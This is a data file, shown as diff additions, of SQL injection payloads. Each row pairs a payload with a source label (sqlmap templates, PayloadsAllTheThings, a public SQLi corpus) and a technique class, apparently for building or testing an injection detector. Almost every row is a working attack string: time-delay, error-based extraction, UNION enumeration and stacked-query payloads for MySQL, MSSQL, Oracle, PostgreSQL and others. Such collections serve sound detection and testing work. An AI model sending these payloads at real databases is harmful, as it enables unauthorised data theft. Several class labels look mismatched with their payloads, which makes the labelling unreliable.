+"admin"" OR 4819=JSON_EXTRACT('{}','qqxjq'||([QUERY])||'qzqjq')",Upstream_sqlmap_XML::error_based.xml,7_JSON_JSONB,7_JSON_JSONB::fa98226613
+"1 OR 4819=CONCAT('qqxjq',([QUERY]),'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::bd6561af24
+"admin"" OR 4819=TO_POSIXTIME(TO_DATE('qqxjq'||([QUERY])||'qzqjq','YYYY'))",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::7c352f164d
+"1' RAISE_ERROR('70001','qqxjq'||([QUERY])||'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::61a5f545aa
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::4c9c278fce
+"admin"" ;DECLARE @qX9a NVARCHAR(4000);SET @qX9a=(SELECT 'qqxjq'+REPLACE(([QUERY]),'%','%%')+'qzqjq');RAISERROR(@qX9a,16,1)",Upstream_sqlmap_XML::error_based.xml,5_Stacked_Query,5_Stacked_Query::8d131d3db0
+"1 and 3580   =      (   select count   (   *   )    from domain.domains as t1,domain.columns as t2,domain.tables as t3   )   --",Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::c4be1c1f1f
+"admin"" RAISE_ERROR('70001','qqxjq'||([QUERY])||'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::e5f4e41686
+"admin"" OR (SELECT (CASE WHEN ([INFERENCE]) THEN NULL ELSE CAST('qX9a' AS NUMERIC) END)) IS NULL",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::bb7a2041b2
+"-8698"" where 1990   =   1990 or    (   8459   =   8459   )   *4906--",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::136aea0505
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::d0361c3096
+"admin"" OR (SELECT (CASE WHEN ([INFERENCE]) THEN NULL ELSE CTXSYS.DRITHSX.SN(1,4819) END) FROM DUAL) IS NULL",Upstream_sqlmap_XML::boolean_blind.xml,3_Error_Based,3_Error_Based::5cd1a23726
+"1'+   (   select 'sbvh' where 8539   =   8539 and 3707   =      (   select count   (   *   )    from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3    )      )    +'",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::23f6bf3098
+or 0 = 0 #,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::13466880f0
+1 AND (SELECT * FROM Users) = 1,PayloadsAllTheThings_PublicRepo,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::1f1c6b068f
+"admin"" AND 4819=bit_shift(CAST('qqxjq'||([QUERY])||'qzqjq' AS INTEGER),1)",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::bc59ccf97d
+"1   )    as skby where 4269   =   4269 or elt   (   6272   =   6272,sleep   (   5    )      )    --",Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::e6e82abc3a
+1' OR 4819=DBMS_UTILITY.SQLID_TO_SQLHASH('qqxjq'||([QUERY])||'qzqjq'),Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::dee468a5db
+"-9289    )      )     or make_set   (   5101   =   9919,9919   )    and     (      (    8977   =   8977",Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::0efe240a62
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)))--",PayloadsAllTheThings_PublicRepo,6_Encoding_Tamper,6_Encoding_Tamper::f42d89c481
+28 %,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::cfc8d626a8
+"1 AND (SELECT 4819 FROM(SELECT COUNT(*),CONCAT('qqxjq',([QUERY]),'qzqjq',FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::f106f05d4c
+&&SLEEP(5)#,PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::b757eefeea
+"UNION ALL SELECT 1,2,3--",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::2305118ed9
+1 ([INFERENCE])*1,Upstream_sqlmap_XML::boolean_blind.xml,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::479a0d16ab
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12--",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::604cc4bfd2
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::b480adcbd1
+"admin"" AND CASE WHEN [INFERENCE] THEN 4819 ELSE JSON('qX9a') END",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::1b76f04222
+"1 AND 4819=ROTATELEFT(CAST('qqxjq'||([QUERY])||'qzqjq' AS INT),1)",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::ff7a55171c
+1    )      )     as dgso where 4654   =   4654 and 2853   =   cast    (      (    chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113    )      )    ||   (   select    (   case when    (   2853   =   2853   )    then 1 else 0 end    )      )    ::text||   (   chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )     as numeric   )   --,Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::b9921ec7ab
+"1"" or 5286   =      (   select count   (   *   )    from all_users t1,all_users t2,all_users t3,all_users t4,all_users t5   )    and ""uosc""   =   ""uosc",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::32cbd12c78
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::20238421ff
+"1 GTID_SUBSET(CONCAT('qqxjq',([QUERY]),'qzqjq'),4819)",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::a9bd93ac3c
+"1 or    (   select 9173 from   (   select count   (   *   )   ,concat   (   0x7171706a71,   (   select    (   elt   (   9173   =   9173,1    )      )       )   ,0x717a767a71,floor   (   rand   (   0   )   *2    )      )    x from information_schema.character_sets group by x   )   a   )   # cqqs",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::b6a130bab6
+"1""   )    where 9570   =   9570 rlike    (   select    (   case when    (   1642   =   3686   )    then 1 else 0x28 end    )      )    --",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::d90abad5a8
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::bacf142027
+1' (SELECT (CASE WHEN ([INFERENCE]) THEN 4819 ELSE 1/(SELECT 0)::INT END)),Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::d3e0a44939
+1   )    where 7165   =   7165 and sleep   (   5   )   #,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::1bb496c109
+1   )    or 6793   =      (   select 6793 from pg_sleep   (   5    )      )     and    (   7015   =   7015,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::4d12280305
+"1,(CAST('qqxjq'||([QUERY])::text||'qzqjq' AS NUMERIC))",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::9a221dc633
+"-1 UNION SELECT 1 INTO @,@,@",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::53cf525c98
+select case when 7649   =   9297 then 1 else null end--,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::bd11971201
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::4e608fcc0f
+"-1270'||   (   select 'mgdi' where 6785   =   6785 union all select 6785,6785#",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::60da09e869
+"1""    )      )       )    or sleep   (   5   )    and     (      (       (   ""eran""   =   ""eran",Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::9740b1178d
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)))",PayloadsAllTheThings_PublicRepo,6_Encoding_Tamper,6_Encoding_Tamper::cd7ed3d19d
+"1 or 8315   =      (   select count   (   *   )    from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3   )   -- cbsd",Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::ad2abb699a
+"admin"" AND 4819=UTL_INADDR.GET_HOST_ADDRESS('qqxjq'||([QUERY])||'qzqjq')",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::ae45b5938d
+"1' where 7014   =   7014 or 8466   =   benchmark   (   5000000,md5   (   0x694a4745    )      )    --",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::80defdf80d
+"1'    )      )     as uuuk where 7234   =   7234 and 6537   =   dbms_pipe.receive_message   (   chr   (   76   )   ||chr   (   116   )   ||chr   (   117   )   ||chr   (   65   )   ,5   )   --",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::50c4329841
+-2393%'    )      )     union all select 2772--,Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::d3a4f8f59e
+"admin"" OR ERROR(CONCAT('qqxjq',([QUERY]),'qzqjq')) IS NOT NULL",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::672681203a
+"1""   )    or extractvalue   (   1297,concat   (   0x5c,0x7171706a71,   (   select    (   elt   (   1297   =   1297,1    )      )       )   ,0x717a767a71    )      )     and    (   ""cdnc"" like ""cdnc",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::c057904098
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::233ace7972
+"-9505'    )      )       )    or 5023   =   ctxsys.drithsx.sn   (   5023,   (   chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   5023   =   5023   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )       )    and     (      (       (   'qhdg'   =   'qhdg",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::24778e53bc
+"1',   (   convert   (   int,   (   select char   (   113   )   +char   (   113   )   +char   (   112   )   +char   (   106   )   +char   (   113   )   +   (   select    (   case when    (   4932   =   4932   )    then char   (   49   )    else char   (   48   )    end    )      )    +char   (   113   )   +char   (   122   )   +char   (   118   )   +char   (   122   )   +char   (   113    )      )        )      )",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::06eb39b2ec
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::1737d1ad5e
+1%' and sleep   (   5   )    and '%'   =   ',Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::ef8c8dc545
+"1'   )    and elt   (   4249   =   4249,7259   )    and    (   'ifca' like 'ifca",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::820daee387
+"-3756'   )    union all select 1034,1034,1034--",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::372be35dbe
+1%'   )    and 4386   =   utl_inaddr.get_host_address   (   chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4386   =   4386   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )     and    (   '%'   =   ',Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::ef8c8dc545
+"-2448%""   )    or 3038   =   3038",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::9bd66fb511
+-9120'    )      )     or 8571   =   8571--,Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::e8773804f6
+"admin"" AND 4819=CONCAT('qqxjq',([QUERY]),'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::f38b15e842
+1'    )      )     and    (   1427   =   5813   )   *5813 and     (      (    'estb' like 'estb,Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::2a86d39d94
+"1""   )    where 2496   =   2496",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::12f32e94a5
+1'    )      )       )    and    (   3020   =   3020   )   *6703 and     (      (       (   'qfxg'   =   'qfxg,Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::95c8586b11
+"1',GTID_SUBSET(CONCAT('qqxjq',([QUERY]),'qzqjq'),4819)",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::f869fd6239
+UNION ALL SELECT 1--,PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::e17395fb7f
+-7746'    )      )       )    or 4144   =      (   select upper   (   xmltype   (   chr   (   60   )   ||chr   (   58   )   ||chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4144   =   4144   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113   )   ||chr   (   62    )      )       )    from dual   )    and     (      (       (   'itxy' like 'itxy,Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::142449c70e
+"1' or row   (   1045,7562   )   >   (   select count   (   *   )   ,concat   (   0x7171706a71,   (   select    (   elt   (   1045   =   1045,1    )      )       )   ,0x717a767a71,floor   (   rand   (   0   )   *2    )      )    x from    (   select 8488 union select 5584 union select 3051 union select 1210   )   a group by x   )    and 'kdxg' like 'kdxg",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::d9a5025c06
+-2679'    )      )       )    or 4747   =   dbms_utility.sqlid_to_sqlhash    (      (    chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4747   =   4747   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )       )    and     (      (       (   'cutk' like 'cutk,Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::340bdd3aca
+"1%""    )      )     waitfor delay '0:0:5' and     (      (    ""%""   =   """,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::2e1e124a2b
+1' ;SELECT (CASE WHEN ([INFERENCE]) THEN 4819 ELSE 4819*(SELECT 4819 FROM INFORMATION_SCHEMA.PLUGINS) END),Upstream_sqlmap_XML::boolean_blind.xml,5_Stacked_Query,5_Stacked_Query::e6fe0ece07
+"or SLEEP(5)=""",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::bc6287f608
+"1"" where 9461   =   9461",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::0122ab2906
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::44b93aa8ec
+1'   )    or 6793   =      (   select 6793 from pg_sleep   (   5    )      ),Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::0bffe4c663
+"1' OR 4819=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||'qqxjq'||(REPLACE(REPLACE(REPLACE(REPLACE(([QUERY]),' ','[SPACE_REPLACE]'),'$','[DOLLAR_REPLACE]'),'@','[AT_REPLACE]'),'#','[HASH_REPLACE]'))||'qzqjq'||CHR(62))) FROM DUAL)",Upstream_sqlmap_XML::error_based.xml,6_Encoding_Tamper,6_Encoding_Tamper::bd7f28a255
+"admin"" (SELECT * FROM GENERATE_SERIES(4819,4819,CASE WHEN ([INFERENCE]) THEN 1 ELSE 0 END) LIMIT 1)",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::a2ae5ffa1c
+"1' (SELECT * FROM GENERATE_SERIES(4819,4819,CASE WHEN ([INFERENCE]) THEN 1 ELSE 0 END) LIMIT 1)",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::40fcecdf6e
+"1',(SELECT 4819 FROM (SELECT JSON_KEYS((SELECT CONVERT((SELECT CONCAT('qqxjq',([QUERY]),'qzqjq')) USING utf8))))x)",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::a51425fee9
+"1,(SELECT 4819 FROM (SELECT EXP(~(SELECT * FROM (SELECT CONCAT('qqxjq',([QUERY]),'qzqjq','x'))x)))s)",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::e93c7683d9
+""" OR 1 = 1 -- -",PayloadsAllTheThings_PublicRepo,1_Boolean_Based,1_Boolean_Based::1b223459cd
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::b0d994343c
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)))#",PayloadsAllTheThings_PublicRepo,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::8abab5b7f3
+&&SLEEP(5),PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::ea05eafec1
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::020917d46f
+"-3437   )    union all select 7774,7774,7774--",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::0895eed787
+"&noon: select * from users where id = 1 or $+<$ union select 1,@@VERSION -- 1",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::063a43d24c
+"1,(SELECT (CASE WHEN ([INFERENCE]) THEN 1 ELSE 1/(SELECT 0)::INT END))",Upstream_sqlmap_XML::boolean_blind.xml,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::3881787033
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::73bbf5ad2a
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::dd308fd023
+-3880   )    or 4144   =      (   select upper   (   xmltype   (   chr   (   60   )   ||chr   (   58   )   ||chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4144   =   4144   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113   )   ||chr   (   62    )      )       )    from dual   )    and    (   5194   =   5194,Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::13a5e29cb1
+1 and 9412   =   6877#,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::2b50d8cc7c
+"1'   )    where 3331   =   3331 or 5356   =      (   select count   (   *   )    from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7   )   --",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::fa00b1289f
+1 ;SELECT (CASE WHEN ([INFERENCE]) THEN 4819 ELSE 1/(SELECT 0)::INT END),Upstream_sqlmap_XML::boolean_blind.xml,5_Stacked_Query,5_Stacked_Query::b071ab18d1
+"admin"" ;IIF([INFERENCE],1,1/0)",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::771aed9a9f
+"1' where 9222   =   9222 and 3707   =      (   select count   (   *   )    from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3   )   --",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::662fdc5dcf
+1'   )    waitfor delay '0:0:5' and    (   'fpnh'   =   'fpnh,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::1a38b1ea5e
+"1 OR ROW(4819,[RANDNUM1])>(SELECT COUNT(*),CONCAT('qqxjq',([QUERY]),'qzqjq',FLOOR(RAND(0)*2))x FROM (SELECT [RANDNUM2] UNION SELECT [RANDNUM3] UNION SELECT [RANDNUM4] UNION SELECT [RANDNUM5])a GROUP BY x)",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::0ae2ec16b7
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::d32a244153
+"admin"" )  or  ( ""1"" = ""1""/*",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::f2cc130953
+"1'    )      )     or 7427   =   dbms_pipe.receive_message   (   chr   (   116   )   ||chr   (   87   )   ||chr   (   90   )   ||chr   (   109   )   ,5   )   --",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::947d005dee
+-5970' where 2769   =   2769 union all select 2769--,Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::2bdb9063d5
+1 AND CASE WHEN [INFERENCE] THEN 4819 ELSE JSON('qX9a') END,Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::af9410fed2
+"-7868' in boolean mode   )    union all select 5117,5117,5117,5117,5117,5117,5117,5117,5117#",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::abfc541010
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::244eedf20b
+"-8919"" or 4747   =   dbms_utility.sqlid_to_sqlhash    (      (    chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4747   =   4747   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )       )    and ""nstr""   =   ""nstr",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::71f6b407ab
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)))#",PayloadsAllTheThings_PublicRepo,6_Encoding_Tamper,6_Encoding_Tamper::4e6eff2690
+1 or pg_sleep(5)--,PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::3fd67ec58d
+1'    )      )       )    and    (   5995   =   9618   )   *9618 and     (      (       (   'nagr' like 'nagr,Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::9c93de4ebe
+1' in boolean mode   )    or    (   select * from    (   select   (   sleep   (   5    )      )       )   sddo   )   #,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::10eaafd1ad
+1 OR 4819=UTL_INADDR.GET_HOST_ADDRESS('qqxjq'||([QUERY])||'qzqjq'),Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::94c52ebe3c
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::cce21165e9
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::ce90d26936
+1)) or pg_sleep(5)--,PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::0910eb1f21
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::0b1ead403e
+"-6381%"" or 8571   =   8571--",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::b537cf0b88
+"admin"" AND 4819=CONVERT(INT,(SELECT 'qqxjq'+([QUERY])+'qzqjq'))",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::038dc4c1a5
+"1' OR EXTRACTVALUE(4819,CONCAT('\','qqxjq',([QUERY]),'qzqjq'))",Upstream_sqlmap_XML::error_based.xml,3_Error_Based,3_Error_Based::0676737d89
+"1""   )    as nqtn where 5606   =   5606 and 9660   =      (   select count   (   *   )    from all_users t1,all_users t2,all_users t3,all_users t4,all_users t5   )   --",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::491118001b
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::e8ddf8b089
+; if not   (   select system_user   )    <> 'sa' waitfor delay '0:0:2' --,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::b0487abc39
+"1' where 1628   =   1628 and 6510   =      (   select count   (   *   )    from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7   )   --",Public_Firdhokk_SQLi_Corpus,1_Boolean_Based,1_Boolean_Based::1482889fc8
+"1' and 3202   =   like   (   'abcdefg',upper   (   hex   (   randomblob   (   500000000/2    )      )        )      )     and 'rpiz' like 'rpiz",Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::412911702e
+"1' ;IIF([INFERENCE],1,1/0)",Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::d31de2001c
+or SLEEP(5),PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::b55f6d3783
+-6222    )      )     or 4493   =   utl_inaddr.get_host_address   (   chr   (   113   )   ||chr   (   113   )   ||chr   (   112   )   ||chr   (   106   )   ||chr   (   113   )   ||   (   select    (   case when    (   4493   =   4493   )    then 1 else 0 end   )    from dual   )   ||chr   (   113   )   ||chr   (   122   )   ||chr   (   118   )   ||chr   (   122   )   ||chr   (   113    )      )     and     (      (    3230   =   3230,Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::9017f5d547
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::3a18461f74
+1 OR [INFERENCE],Upstream_sqlmap_XML::boolean_blind.xml,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::6d2147a84a
+1' AND 4819=PARSE_DATA_SIZE('qqxjq'||CAST(([QUERY]) AS VARCHAR)||'qzqjq'),Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::dee468a5db
